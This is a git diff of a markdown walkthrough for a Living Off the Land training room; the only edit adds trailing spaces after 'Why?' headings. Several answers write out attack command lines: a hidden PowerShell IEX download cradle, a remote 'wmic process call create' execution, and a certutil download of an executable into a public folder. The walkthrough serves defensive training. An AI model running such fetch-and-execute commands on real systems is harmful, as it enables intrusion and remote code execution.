@@ -31,7 +31,7 @@ In this room, we look at **Living Off the Land (LotL)** attacks, where adversari
 
 **Answer**: `GTFOBins`
 
-**Why?**
+**Why?**  
 While **LOLBAS** documents Living Off The Land Binaries and Scripts for Windows, **GTFOBins** is the public community-curated catalog that documents native Unix and Linux binaries and how attackers can abuse them for shell breakouts, privilege escalation, and file transfers.
 
 ![](../../assets/Pasted%20image%2020261111144546.png)
@@ -41,7 +41,7 @@ While **LOLBAS** documents Living Off The Land Binaries and Scripts for Windows,
 
 **Answer**: `Sysinternals`
 
-**Why?**
+**Why?**  
 Microsoft's **Sysinternals** suite includes signed administrative utilities like `PsExec` (for remote execution) and `Autoruns` (for persistence inspection and manipulation) that threat actors frequently abuse because they are trusted and blend into normal admin workflows.
 
 ![](../../assets/Pasted%20image%2020261111144741.png)
@@ -51,7 +51,7 @@ Microsoft's **Sysinternals** suite includes signed administrative utilities like
 
 **Answer**: `T1546.003`
 
-**Why?**
+**Why?**  
 Following the MITRE ATT&CK link in the **APT29 (Nobelium) - PowerShell and WMI for Persistence and Execution** section shows that **Event Triggered Execution: Windows Management Instrumentation Event Subscription** has the sub-technique ID **`T1546.003`**.
 
 ![](../../assets/Pasted%20image%2020261111144947.png)
@@ -62,7 +62,7 @@ Following the MITRE ATT&CK link in the **APT29 (Nobelium) - PowerShell and WMI f
 
 **Answer**: `SMB`
 
-**Why?**
+**Why?**  
 Checking the Cobalt Strike **Peer2Peer Listeners** documentation shows that beacons communicate laterally across internal hosts using **TCP** or **`SMB`** named-pipe beacons (`link [target] [pipe]`), allowing internal beacons to relay commands without reaching out to the external C2 server directly.
 
 ![](../../assets/Pasted%20image%2020261111150240.png)
@@ -73,7 +73,7 @@ Checking the Cobalt Strike **Peer2Peer Listeners** documentation shows that beac
 
 **Answer**: `IEX`
 
-**Why?**
+**Why?**  
 In PowerShell download cradles (`powershell -NoP -NonI -W Hidden -Exec Bypass -Command "IEX (New-Object System.Net.WebClient).DownloadString('http://...')"`) the **`IEX`** (`Invoke-Expression`) cmdlet takes the downloaded script string and immediately executes it in memory.
 
 ![](../../assets/Pasted%20image%2020261111150342.png)
@@ -83,7 +83,7 @@ In PowerShell download cradles (`powershell -NoP -NonI -W Hidden -Exec Bypass -C
 
 **Answer**: `create`
 
-**Why?**
+**Why?**  
 When abusing `WMIC` for local or remote process execution (`wmic /node:TARGETHOST process call create "powershell ..."`), the **`create`** keyword is what instructs WMI to spawn the new process.
 
 ![](../../assets/Pasted%20image%2020261111150516.png)
@@ -93,7 +93,7 @@ When abusing `WMIC` for local or remote process execution (`wmic /node:TARGETHOS
 
 **Answer**: `6 Malicious / 4 Not Malicious`
 
-**Why?**
+**Why?**  
 In the **Living Off The Land - Alert Review** simulator, we inspect the full command line and execution context of all 10 alerts:
 - **Malicious (6 alerts)**:
   1. `Certutil download to Public: certutil -urlcache -split -f "https://downloads.tryhatme.com/agents/agent.exe" C:\Users\Public\agent.exe` -> Abusing `certutil.exe` as a downloader to drop an executable in `C:\Users\Public\`.
